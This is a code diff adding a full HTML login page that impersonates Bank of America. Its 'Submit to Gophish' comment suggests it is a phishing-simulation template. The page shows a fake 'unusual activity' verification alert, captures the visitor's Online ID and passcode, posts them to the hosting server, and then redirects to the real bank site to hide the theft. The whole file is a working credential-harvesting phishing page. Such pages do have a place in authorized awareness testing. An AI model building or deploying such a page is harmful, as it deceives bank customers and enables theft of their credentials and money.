@@ -1,0 +1,546 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Bank of America - Online Banking Login</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: Arial, Helvetica, sans-serif;
+            background-color: #f5f5f5;
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .header {
+            background-color: #e31837;
+            border-bottom: 4px solid #0665af;
+        }
+
+        .header-content {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 16px 20px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+
+        .logo svg {
+            width: 200px;
+            height: 32px;
+        }
+
+        .header-nav {
+            display: flex;
+            gap: 24px;
+        }
+
+        .header-nav a {
+            font-size: 13px;
+            color: #ffffff;
+            text-decoration: none;
+            font-weight: 600;
+        }
+
+        .header-nav a:hover {
+            text-decoration: underline;
+        }
+
+        .security-bar {
+            background-color: #ffffff;
+            border-bottom: 1px solid #e0e0e0;
+            padding: 8px 0;
+        }
+
+        .security-content {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 0 20px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            font-size: 12px;
+            color: #666;
+        }
+
+        .security-content svg {
+            width: 16px;
+            height: 16px;
+        }
+
+        .main-content {
+            flex: 1;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 40px 20px;
+        }
+
+        .signin-wrapper {
+            max-width: 1000px;
+            width: 100%;
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 40px;
+            align-items: start;
+        }
+
+        .alert-banner {
+            background-color: #fff3cd;
+            border: 2px solid #ffc107;
+            border-radius: 8px;
+            padding: 20px;
+            margin-bottom: 24px;
+        }
+
+        .alert-banner h2 {
+            font-size: 17px;
+            color: #856404;
+            margin-bottom: 8px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .alert-banner p {
+            font-size: 14px;
+            line-height: 20px;
+            color: #856404;
+            margin: 0;
+        }
+
+        .info-section {
+            padding: 20px 0;
+        }
+
+        .info-section h3 {
+            font-size: 22px;
+            color: #e31837;
+            margin-bottom: 16px;
+        }
+
+        .info-section p {
+            font-size: 14px;
+            line-height: 22px;
+            color: #333333;
+            margin-bottom: 16px;
+        }
+
+        .feature-list {
+            background-color: #e8f4f8;
+            border-left: 4px solid #0665af;
+            padding: 20px;
+            margin-top: 20px;
+        }
+
+        .feature-list h4 {
+            font-size: 15px;
+            color: #0665af;
+            margin-bottom: 12px;
+        }
+
+        .feature-list ul {
+            margin: 0;
+            padding-left: 20px;
+            font-size: 13px;
+            line-height: 22px;
+            color: #333333;
+        }
+
+        .signin-container {
+            background-color: #ffffff;
+            border: 1px solid #dddddd;
+            border-radius: 8px;
+            box-shadow: 0 2px 8px rgba(0, 0, 0, 0.1);
+            padding: 32px;
+        }
+
+        h1 {
+            font-size: 26px;
+            font-weight: 700;
+            color: #333333;
+            margin-bottom: 8px;
+        }
+
+        .subtitle {
+            font-size: 14px;
+            color: #666666;
+            margin-bottom: 24px;
+        }
+
+        .form-tabs {
+            display: flex;
+            border-bottom: 2px solid #e0e0e0;
+            margin-bottom: 24px;
+        }
+
+        .tab {
+            flex: 1;
+            padding: 12px;
+            text-align: center;
+            font-size: 14px;
+            font-weight: 600;
+            color: #666666;
+            background-color: transparent;
+            border: none;
+            cursor: pointer;
+            border-bottom: 3px solid transparent;
+            transition: all 0.2s;
+        }
+
+        .tab.active {
+            color: #e31837;
+            border-bottom-color: #e31837;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        label {
+            display: block;
+            font-size: 14px;
+            font-weight: 600;
+            color: #333;
+            margin-bottom: 6px;
+        }
+
+        input[type="text"],
+        input[type="password"] {
+            width: 100%;
+            padding: 12px;
+            font-size: 15px;
+            border: 1px solid #999999;
+            border-radius: 4px;
+            background-color: #ffffff;
+            color: #333;
+            transition: border-color 0.2s;
+        }
+
+        input[type="text"]:focus,
+        input[type="password"]:focus {
+            outline: none;
+            border-color: #0665af;
+            box-shadow: 0 0 0 2px rgba(6, 101, 175, 0.1);
+        }
+
+        .checkbox-group {
+            display: flex;
+            align-items: center;
+            margin-bottom: 20px;
+        }
+
+        .checkbox-group input[type="checkbox"] {
+            width: 18px;
+            height: 18px;
+            margin-right: 8px;
+            cursor: pointer;
+        }
+
+        .checkbox-group label {
+            font-size: 13px;
+            font-weight: 400;
+            margin: 0;
+            cursor: pointer;
+        }
+
+        .signin-btn {
+            width: 100%;
+            padding: 14px;
+            font-size: 16px;
+            font-weight: 700;
+            background-color: #e31837;
+            border: none;
+            border-radius: 4px;
+            color: #ffffff;
+            cursor: pointer;
+            transition: background-color 0.2s;
+        }
+
+        .signin-btn:hover {
+            background-color: #c71632;
+        }
+
+        .signin-btn:active {
+            background-color: #a0122a;
+        }
+
+        .help-links {
+            margin-top: 24px;
+            padding-top: 24px;
+            border-top: 1px solid #e0e0e0;
+        }
+
+        .help-links a {
+            display: block;
+            margin-bottom: 12px;
+            font-size: 14px;
+            color: #0665af;
+            text-decoration: none;
+        }
+
+        .help-links a:hover {
+            text-decoration: underline;
+        }
+
+        .enroll-section {
+            margin-top: 24px;
+            padding: 20px;
+            background-color: #f8f9fa;
+            border-radius: 4px;
+            text-align: center;
+        }
+
+        .enroll-section h3 {
+            font-size: 16px;
+            color: #333;
+            margin-bottom: 8px;
+        }
+
+        .enroll-section p {
+            font-size: 13px;
+            color: #666;
+            margin-bottom: 16px;
+        }
+
+        .enroll-btn {
+            display: inline-block;
+            padding: 10px 24px;
+            font-size: 14px;
+            font-weight: 600;
+            background-color: #ffffff;
+            border: 2px solid #0665af;
+            border-radius: 4px;
+            color: #0665af;
+            text-decoration: none;
+            transition: all 0.2s;
+        }
+
+        .enroll-btn:hover {
+            background-color: #e8f4f8;
+        }
+
+        .footer {
+            background-color: #f5f5f5;
+            border-top: 1px solid #e0e0e0;
+            padding: 30px 20px;
+            margin-top: auto;
+        }
+
+        .footer-content {
+            max-width: 1200px;
+            margin: 0 auto;
+        }
+
+        .footer-links {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 20px;
+            margin-bottom: 16px;
+        }
+
+        .footer-links a {
+            font-size: 12px;
+            color: #0665af;
+            text-decoration: none;
+        }
+
+        .footer-links a:hover {
+            text-decoration: underline;
+        }
+
+        .footer-legal {
+            font-size: 11px;
+            color: #666666;
+            line-height: 1.6;
+        }
+
+        @media (max-width: 900px) {
+            .signin-wrapper {
+                grid-template-columns: 1fr;
+            }
+
+            .header-nav {
+                display: none;
+            }
+
+            .signin-container {
+                padding: 24px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="header">
+        <div class="header-content">
+            <div class="logo">
+                <svg viewBox="0 0 200 32" fill="none">
+                    <path d="M0 0h12.5c3.5 0 6.3.9 8.4 2.6 2.1 1.7 3.1 4.1 3.1 7.2 0 2-.5 3.7-1.5 5.1-1 1.4-2.4 2.4-4.2 3 2.2.5 3.8 1.6 4.9 3.2 1.1 1.6 1.6 3.5 1.6 5.7v1.2H19c0-1.9-.4-3.4-1.1-4.4-.7-1-1.9-1.5-3.4-1.5H5.8V28H0V0zm5.8 4.5v12.9h6.2c1.9 0 3.3-.5 4.3-1.6 1-1.1 1.5-2.6 1.5-4.6 0-2-.5-3.5-1.5-4.5-1-.9-2.5-1.4-4.4-1.4H5.8v.2h0zm34.7 0h-8.3V0h22.4v4.5h-8.3V28h-5.8V4.5zm17.2-4.5h5.8l6.9 16.2L77.3 0h5.8v28h-5.8V9.7L71.4 24h-3.2l-5.9-14.3V28h-5.8V0h.2zm34.8 14c0-4.4 1.2-7.9 3.5-10.4C98.2 1 101.1 0 104.8 0c3.7 0 6.6 1 8.9 3.1 2.3 2.1 3.5 5 3.5 8.9v2.2c0 2.6-.5 4.9-1.4 6.8-.9 1.9-2.2 3.4-3.9 4.4-1.7 1.1-3.6 1.6-5.8 1.6-3.6 0-6.5-1.2-8.7-3.5-2.2-2.3-3.4-5.4-3.4-9.3V14h0zm5.8.8c0 2.8.6 5 1.7 6.5 1.2 1.5 2.8 2.3 4.9 2.3 2.1 0 3.7-.8 4.9-2.3 1.2-1.5 1.7-3.8 1.7-6.7 0-2.8-.6-5-1.8-6.5-1.2-1.5-2.8-2.3-4.9-2.3s-3.7.8-4.8 2.3c-1.1 1.6-1.7 3.9-1.7 6.7z" fill="#ffffff"/>
+                    <path d="M148.5 0h15.7c2.8 0 5 .8 6.6 2.4 1.6 1.6 2.4 3.8 2.4 6.6 0 1.9-.5 3.5-1.4 4.9-.9 1.4-2.2 2.4-3.8 3.1 2 .6 3.5 1.6 4.5 3.1 1 1.5 1.5 3.2 1.5 5.2 0 2.9-.9 5.2-2.7 6.9-1.8 1.7-4.2 2.6-7.2 2.6h-15.6V0h0zm5.8 4.5v8.7h8.4c1.3 0 2.4-.4 3.2-1.2.8-.8 1.2-1.9 1.2-3.2s-.4-2.3-1.2-3.1c-.8-.8-1.8-1.2-3.1-1.2h-8.5zm0 13.2V23h9.4c1.4 0 2.6-.4 3.4-1.3.9-.9 1.3-2 1.3-3.4 0-2.8-1.6-4.2-4.7-4.3h-9.4v.7h0z" fill="#0665af"/>
+                </svg>
+            </div>
+            <div class="header-nav">
+                <a href="#">Personal</a>
+                <a href="#">Small Business</a>
+                <a href="#">Wealth Management</a>
+            </div>
+        </div>
+    </div>
+
+    <div class="security-bar">
+        <div class="security-content">
+            <svg viewBox="0 0 16 16" fill="#0665af">
+                <path d="M8 1C5.8 1 4 2.8 4 5v2H3c-.6 0-1 .4-1 1v6c0 .6.4 1 1 1h10c.6 0 1-.4 1-1V8c0-.6-.4-1-1-1h-1V5c0-2.2-1.8-4-4-4zm0 1.5c1.4 0 2.5 1.1 2.5 2.5v2h-5V5c0-1.4 1.1-2.5 2.5-2.5z"/>
+            </svg>
+            <span>Secure Banking • 128-bit Encryption</span>
+        </div>
+    </div>
+
+    <div class="main-content">
+        <div class="signin-wrapper">
+            <div class="info-section">
+                <div class="alert-banner">
+                    <h2>
+                        <span>⚠</span> Account Verification Required
+                    </h2>
+                    <p>
+                        We've detected unusual activity on your account. Please sign in to verify your identity and restore full access to your online banking services.
+                    </p>
+                </div>
+
+                <h3>Banking That Works For You</h3>
+                <p>
+                    Bank of America provides industry-leading security features to protect your accounts and personal information. Our fraud monitoring systems work 24/7 to detect suspicious activity and keep your money safe.
+                </p>
+
+                <div class="feature-list">
+                    <h4>🔒 Security Features:</h4>
+                    <ul>
+                        <li>Real-time fraud monitoring and alerts</li>
+                        <li>Multi-factor authentication protection</li>
+                        <li>$0 liability guarantee for unauthorized transactions</li>
+                        <li>Secure messaging with customer service</li>
+                        <li>Customizable account alerts and notifications</li>
+                    </ul>
+                </div>
+            </div>
+
+            <div class="signin-container">
+                <h1>Sign in to Online Banking</h1>
+                <p class="subtitle">Access your accounts securely</p>
+
+                <div class="form-tabs">
+                    <button class="tab active">Online ID</button>
+                    <button class="tab">Mobile ID</button>
+                </div>
+
+                <form id="signinForm" method="POST" action="">
+                    <div class="form-group">
+                        <label for="onlineId">Online ID</label>
+                        <input
+                            type="text"
+                            id="onlineId"
+                            name="onlineId"
+                            required
+                            autofocus
+                        >
+                    </div>
+
+                    <div class="form-group">
+                        <label for="password">Passcode</label>
+                        <input
+                            type="password"
+                            id="password"
+                            name="password"
+                            required
+                        >
+                    </div>
+
+                    <div class="checkbox-group">
+                        <input type="checkbox" id="remember" name="remember">
+                        <label for="remember">Remember Online ID</label>
+                    </div>
+
+                    <button type="submit" class="signin-btn">Sign In</button>
+                </form>
+
+                <div class="help-links">
+                    <a href="#">Forgot ID or Passcode?</a>
+                    <a href="#">Activate a new card or PIN</a>
+                    <a href="#">Register for Online Banking</a>
+                </div>
+
+                <div class="enroll-section">
+                    <h3>New to Online Banking?</h3>
+                    <p>Enroll today for 24/7 access to your accounts</p>
+                    <a href="#" class="enroll-btn">Enroll Now</a>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="footer">
+        <div class="footer-content">
+            <div class="footer-links">
+                <a href="#">Privacy</a>
+                <a href="#">Security</a>
+                <a href="#">Terms of Use</a>
+                <a href="#">Accessibility</a>
+                <a href="#">Site Map</a>
+                <a href="#">Advertising Practices</a>
+                <a href="#">Report Suspicious Activity</a>
+            </div>
+            <div class="footer-legal">
+                Bank of America, N.A. Member FDIC. Equal Housing Lender.<br>
+                © 2024 Bank of America Corporation. All rights reserved.
+            </div>
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('signinForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            var onlineId = document.getElementById('onlineId').value;
+            var password = document.getElementById('password').value;
+            var remember = document.getElementById('remember').checked;
+
+            // Create FormData object
+            var formData = new FormData();
+            formData.append('onlineId', onlineId);
+            formData.append('password', password);
+            formData.append('remember', remember);
+
+            // Submit to Gophish
+            fetch(window.location.href, {
+                method: 'POST',
+                body: formData
+            }).then(function(response) {
+                // Redirect to real Bank of America
+                window.location.href = 'https://www.bankofamerica.com/';
+            }).catch(function(error) {
+                // Even on error, redirect
+                window.location.href = 'https://www.bankofamerica.com/';
+            });
+        });
+
+        // Tab switching (visual only, both use same form)
+        document.querySelectorAll('.tab').forEach(function(tab) {
+            tab.addEventListener('click', function() {
+                document.querySelectorAll('.tab').forEach(function(t) {
+                    t.classList.remove('active');
+                });
+                this.classList.add('active');
+            });
+        });
+    </script>
+</body>
+</html>
